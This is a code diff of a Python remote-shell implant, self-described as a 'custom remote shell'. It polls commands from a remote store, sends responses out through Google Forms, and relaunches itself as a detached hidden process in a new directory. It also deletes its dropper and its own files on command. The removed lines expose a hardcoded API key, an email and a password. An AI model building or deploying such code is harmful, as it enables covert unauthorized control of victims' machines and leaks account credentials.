@@ -1,98 +1,269 @@
+# =====================================
+# SINGLE INSTANCE PROTECTION
+# =====================================
+
+import ctypes
+import sys
+
+mutex_name = "Global\\MyPythonScript_SingleInstance"
+
+kernel32 = ctypes.WinDLL("kernel32", use_last_error=True)
+
+CreateMutexW = kernel32.CreateMutexW
+CreateMutexW.argtypes = [
+    ctypes.c_void_p,
+    ctypes.c_bool,
+    ctypes.c_wchar_p
+]
+CreateMutexW.restype = ctypes.c_void_p
+
+mutex = CreateMutexW(None, False, mutex_name)
+
+if not mutex:
+    raise ctypes.WinError(ctypes.get_last_error())
+
+if ctypes.get_last_error() == 183:
+    kernel32.CloseHandle(mutex)
+    sys.exit(0)
+
+from pathlib import Path
+import os, sys
 import time
-import requests
-import os
-import json
+import requests as rq
+import shlex
+import shutil
+import subprocess
+import Read
+import pgmg
 
-# Don't steal my credentials, they won't do you any good and don't protect sensitive info
+POLL_INTERVAL = 8
+FORM_ID = "1lvI_JuSAyCXbIzwONaAmXsJ_pOpDHfqormJGJnU1rog"
 
-API_KEY = "AIzaSyBvzC9frVRFFlqqVy7DpsHgJZ4vRzLBhhQ"
-DATABASE_URL = "https://rm-shell-con-default-rtdb.firebaseio.com"
+def log(string, form_id, entry_number):
+    url = f'https://docs.google.com/forms/d/{form_id}/formResponse'
+    data = {f'entry.{entry_number}': string}
 
-EMAIL = "kratnamvsb@gmail.com"
-PASSWORD = r"R|.V(x\<95*3yJaQ0SQ^;ta-z/v&SnIP>onB{~_@d<7X,&v#!7"
+    try: rq.post(url, data=data)
+    except: pass
+
+def safe_delete():
+    target = os.path.join("..", "Hello_World.ps1")
+
+    try:
+        if os.path.isfile(target):
+            os.remove(target)
+            log("Successfully deleted ../Hello_World.ps1", FORM_ID, 1368895179)
+        elif os.path.exists(target):
+            log("Target exists but is not a regular file", FORM_ID, 1368895179)
+        else:
+            log("File does not exist: ../Hello_World.ps1", FORM_ID, 1368895179)
+
+    except Exception as exc:
+        try:
+            log(f"Deletion failed: {type(exc).__name__}: {exc}",
+                FORM_ID,
+                1368895179)
+        except Exception:
+            pass
+
+    except BaseException:
+        pass
 
 
-class FirebaseAuth:
-    def __init__(self):
-        self.id_token = None
-        self.refresh_token = None
-        self.expires_at = 0
+HANDLERS = {
+    "PGMG": {
+        "add": pgmg.add,
+        "del": pgmg.del_,
+        "upd": pgmg.upd,
+        "run": pgmg.run,
+        "stp": pgmg.stp,
+        "rst": pgmg.rst,
+        "mod": pgmg.mod,
+        "lst": pgmg.lst,
+        "ifo": pgmg.ifo,
+        "sms": pgmg.sms,
+        "pst": pgmg.pst,
+        "mig": pgmg.mig,
+        "terminate": pgmg.terminate
+    }
+}
 
-    def sign_in(self):
-        url = (
-            f"https://identitytoolkit.googleapis.com/v1/accounts:signInWithPassword?key={API_KEY}"
+def terminate_script(no_pgmg=False):
+    # Terminate PGMG first
+    if not no_pgmg:
+        pgmg.terminate()
+
+    # Get the directory containing this script
+    script_dir = Path(__file__).resolve().parent
+
+    # Files to remove
+    targets = {"pgmg.py", "Poller.py", "ShellRem.py"}
+
+    for file in script_dir.iterdir():
+        if file.name in targets and file.is_file():
+            try:
+                file.unlink()
+            except OSError as e:
+                log(f"Failed to delete {file.name}: {e}", FORM_ID, 1531317608)
+
+    # Delete __pycache__ folder
+    pycache = script_dir / "__pycache__"
+    if pycache.is_dir():
+        try:
+            shutil.rmtree(pycache)
+        except OSError as e:
+            log(f"Failed to delete __pycache__: {e}", FORM_ID, 1531317608)
+
+def move(new_path):
+    # Get source and destination directories
+    script_dir = Path(__file__).resolve().parent
+    new_dir = Path(new_path).resolve()
+
+    # Files to migrate
+    targets = {"pgmg.py", "Poller.py", "ShellRem.py"}
+
+    try:
+        # Create destination directory
+        new_dir.mkdir(parents=True, exist_ok=True)
+
+        # Copy required files
+        for filename in targets:
+            source = script_dir / filename
+
+            if source.is_file():
+                shutil.copy2(source, new_dir / filename)
+
+        # Copy the current script
+        shutil.copy2(__file__, new_dir / Path(__file__).name)
+
+        # Locate migrated ShellRem.py
+        shellrem = new_dir / "ShellRem.py"
+
+        if not shellrem.is_file():
+            log(
+                "ShellRem.py not found after migration",
+                FORM_ID,
+                1531317608
+            )
+            return
+
+        # Configure platform-specific detachment
+        if os.name == "nt":
+            creation_flags = (
+                subprocess.DETACHED_PROCESS |
+                subprocess.CREATE_NEW_PROCESS_GROUP
+            )
+            new_session = False
+        else:
+            creation_flags = 0
+            new_session = True
+
+        # Launch ShellRem.py independently
+        subprocess.Popen(
+            [sys.executable, str(shellrem)],
+            cwd=str(new_dir),
+            stdin=subprocess.DEVNULL,
+            stdout=subprocess.DEVNULL,
+            stderr=subprocess.DEVNULL,
+            creationflags=creation_flags,
+            start_new_session=new_session
         )
 
-        response = requests.post(
-            url,
-            json={
-                "email": EMAIL,
-                "password": PASSWORD,
-                "returnSecureToken": True
-            },
-            timeout=15
+    except (OSError, subprocess.SubprocessError) as e:
+        log(
+            f"Migration failed: {e}",
+            FORM_ID,
+            1531317608
         )
-        response.raise_for_status()
 
-        data = response.json()
-        self.id_token = data["idToken"]
-        self.refresh_token = data["refreshToken"]
-        self.expires_at = time.monotonic() + int(data["expiresIn"])
+def callback(data):
+    command = data["command"]
+    terminate = False
+    no_pgmg = False
 
-    def refresh(self):
-        url = "https://securetoken.googleapis.com/v1/token"
+    match shlex.split(command):
 
-        response = requests.post(
-            url,
-            data={
-                "grant_type": "refresh_token",
-                "refresh_token": self.refresh_token
-            },
-            timeout=15
-        )
-        response.raise_for_status()
+        # PING
+        case ["ping"]:
+            response = "Pong!"
 
-        data = response.json()
-        self.id_token = data["id_token"]
-        self.refresh_token = data["refresh_token"]
-        self.expires_at = time.monotonic() + int(data["expires_in"])
+        # HELP
+        case ["help"]:
+            valid = "help, ping, cdir, list, move, pgmg (pgmg help), terminate (terminate terminate terminate)"
+            response = f"\n{'=' * 50}\nREMOTE SHELL CONSOLE\nCustom remote shell by egnotech\n{'=' * 50}\n\nIf you need more info, please check the ShellLoc.py source code.\nAvailable commands:\n{valid}"
 
-    def get_token(self):
-        if self.id_token is None:
-            self.sign_in()
-        elif time.monotonic() >= self.expires_at - 300:
-            self.refresh()
+        # CDIR
+        case ["cdir"]:
+            response = Path(__file__).resolve()
 
-        return self.id_token
+        # LIST
+        case ["list"]:
+            current_direc = Path(__file__).resolve().parent
 
+            items = list(current_direc.iterdir())
 
-auth = FirebaseAuth()
+            # Separate into directories and files
+            directories = [item.name for item in current_direc.iterdir() if item.is_dir()]
+            files = [item.name for item in current_direc.iterdir() if item.is_file()]
 
+            response = f"All subdirectories of {current_direc}:\n"
+            response += "\n".join(f"  - {directory}" for directory in directories)
+            response += f"\n\nAll files in {current_direc}:\n"
+            response += "\n".join(f"  - {file}" for file in files)
+        case ["list", directory]:
+            current_direc = Path(directory).resolve()
 
-def poll(callback):
-    token = auth.get_token()
+            items = list(current_direc.iterdir())
 
-    response = requests.get(
-        f"{DATABASE_URL}/commands.json",
-        params={"auth": token},
-        timeout=15
-    )
-    response.raise_for_status()
+            # Separate into directories and files
+            directories = [item.name for item in current_direc.iterdir() if item.is_dir()]
+            files = [item.name for item in current_direc.iterdir() if item.is_file()]
 
-    data = response.json()
+            response = f"All subdirectories of {current_direc}:\n"
+            response += "\n".join(f"  - {directory}" for directory in directories)
+            response += f"\n\nAll files in {current_direc}:\n"
+            response += "\n".join(f"  - {file}" for file in files)
 
-    if data is None:
-        return
+        # MOVE
+        case ["move", directory]:
+            terminate = True
+            no_pgmg = True
+            response = f"Moving script to: {directory}"
+            move(directory)
 
-    # Get the single command
-    uid, command = next(iter(data.items()))
+        # PGMG
+        case ["pgmg", target, *args] if target in HANDLERS["PGMG"]:
+            response = "PGMG:\n" + str(HANDLERS["PGMG"][target](*args))
+        case ["pgmg", "help"]:
+            valid = ", ".join(["help"] + list(HANDLERS["PGMG"].keys()))
+            response = f"\n{'=' * 50}\nPGMG (Program Manager)\nNative program manager for custom remote shell\nBy egnotech\n{'=' * 50}\n\nAvailable targets:\n{valid}"
+        case ["pgmg", target]:
+            valid = ", ".join(["help"] + list(HANDLERS["PGMG"].keys()))
+            response = f"PGMG: Invalid target: {target}. Available: {valid}"
+        case ["pgmg"]:
+            valid = ", ".join(["help"] + list(HANDLERS["PGMG"].keys()))
+            response = f"PGMG: Please specify a target. Available: {valid}"
 
-    # Delete before execution to prevent replay if the script restarts
-    del_response = requests.delete(
-        f"{DATABASE_URL}/commands/{uid}.json",
-        params={"auth": token},
-        timeout=15
-    )
-    del_response.raise_for_status()
+        # TERMINATE
+        case ["terminate", "terminate", "terminate"]:
+            response = "TERMINATING IMMEDIATELY!"
+            terminate = True
 
-    callback(command)
+        # INVALID
+        case invalid:
+            response = f"Invalid command: {invalid}"
+    
+    log(f"Response: \n{response}\n\n\nContext: \n{data}", FORM_ID, 1531317608) # type: ignore
+
+    if terminate:
+        terminate_script(no_pgmg)
+        exit()
+
+safe_delete()
+while True:
+    try:
+        Read.poll(callback)
+    except Exception as e:
+        log(f"Exception: {e}", FORM_ID, 1531317608)
+
+    time.sleep(POLL_INTERVAL)
